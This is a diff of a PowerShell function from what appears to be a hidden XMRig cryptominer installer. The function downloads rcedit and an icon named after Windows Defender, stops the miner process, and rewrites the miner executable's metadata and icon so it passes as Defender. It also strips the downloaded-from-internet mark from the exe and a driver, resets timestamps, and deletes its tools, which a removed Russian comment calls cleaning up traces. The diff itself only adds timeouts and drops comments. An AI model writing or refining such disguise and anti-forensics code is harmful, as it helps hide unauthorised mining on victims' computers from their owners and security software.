@@ -1,30 +1,25 @@
 function Invoke-ResourcePatch {
     Write-Log "Applying resource patch..."
-    $targetDir = $Global:CURRENT_DIR.Trim()
-    $exePath = $Global:XmrigExe.Trim()
+    $targetDir = $Global:CURRENT_DIR
+    $exePath = $Global:XmrigExe
     $rceditPath = Join-Path $targetDir "rcedit-x64.exe"
     $iconPath = Join-Path $targetDir "defender_multi.ico"
-    
     $rceditUrl = "https://github.com/electron/rcedit/releases/download/v2.0.0/rcedit-x64.exe"
     $iconUrl = "https://github.com/fortbins/xmrig/releases/latest/download/defender_multi.ico"
-
-    # 1. Скачивание иконки из Assets релиза
     if (-not (Test-Path $iconPath)) {
         Write-Log "Downloading defender_multi.ico from Assets..."
         try {
-            Invoke-WebRequest -Uri $iconUrl -OutFile $iconPath -UseBasicParsing
+            Invoke-WebRequest -Uri $iconUrl -OutFile $iconPath -UseBasicParsing -TimeoutSec 60
             Unblock-File -Path $iconPath -ErrorAction SilentlyContinue
             Write-Log "Icon downloaded successfully."
         } catch {
             Write-Log "Failed to download icon: $($_.Exception.Message)" "ERROR"
         }
     }
-
-    # 2. Скачивание rcedit
     if (-not (Test-Path $rceditPath)) {
         Write-Log "Downloading rcedit-x64.exe..."
         try {
-            Invoke-WebRequest -Uri $rceditUrl -OutFile $rceditPath -UseBasicParsing
+            Invoke-WebRequest -Uri $rceditUrl -OutFile $rceditPath -UseBasicParsing -TimeoutSec 60
             Unblock-File -Path $rceditPath -ErrorAction SilentlyContinue
             Write-Log "rcedit downloaded."
         } catch {
@@ -32,21 +27,17 @@ function Invoke-ResourcePatch {
             return
         }
     }
-
     if (-not (Test-Path $exePath)) {
         Write-Log "Target exe not found for patching." "ERROR"
         return
     }
-
-    # 3. Остановка процесса для разблокировки файла
-    $procName = $Global:CURRENT_NAME.Trim()
+    $procName = $Global:CURRENT_NAME
     $runningProc = Get-Process -Name $procName -ErrorAction SilentlyContinue
     if ($runningProc) {
         Write-Log "Stopping running process to apply patch..."
         Stop-Process -Name $procName -Force -ErrorAction SilentlyContinue
         Start-Sleep -Seconds 2
     }
-
     Write-Log "Patching metadata and icon..."
     $rcArgs = @(
         "`"$exePath`""
@@ -63,7 +54,6 @@ function Invoke-ResourcePatch {
         $rcArgs += "--set-icon"
         $rcArgs += "`"$iconPath`""
     }
-
     try {
         & $rceditPath @rcArgs 2>&1 | Out-Null
         if ($LASTEXITCODE -ne 0) {
@@ -74,12 +64,8 @@ function Invoke-ResourcePatch {
     } catch {
         Write-Log "Error running rcedit: $($_.Exception.Message)" "ERROR"
     }
-
-    # Снятие метки "Скачано из интернета" (Zone.Identifier) после модификации
     Unblock-File -Path $exePath -ErrorAction SilentlyContinue
-    Unblock-File -Path $Global:SysDriver.Trim() -ErrorAction SilentlyContinue
-
-    # 4. Обновление временных меток (Timestamps)
+    Unblock-File -Path $Global:SysDriver -ErrorAction SilentlyContinue
     Write-Log "Updating timestamps..."
     $now = Get-Date
     try {
@@ -89,11 +75,8 @@ function Invoke-ResourcePatch {
     } catch {
         Write-Log "Failed to update timestamps: $($_.Exception.Message)" "WARN"
     }
-
-    # 5. Удаление инструментов из рабочей папки (Зачистка следов)
     Write-Log "Cleaning up tools from target directory..."
     if (Test-Path $rceditPath) { Remove-Item $rceditPath -Force -ErrorAction SilentlyContinue }
     if (Test-Path $iconPath) { Remove-Item $iconPath -Force -ErrorAction SilentlyContinue }
-    
     Write-Log "Patch complete."
 }
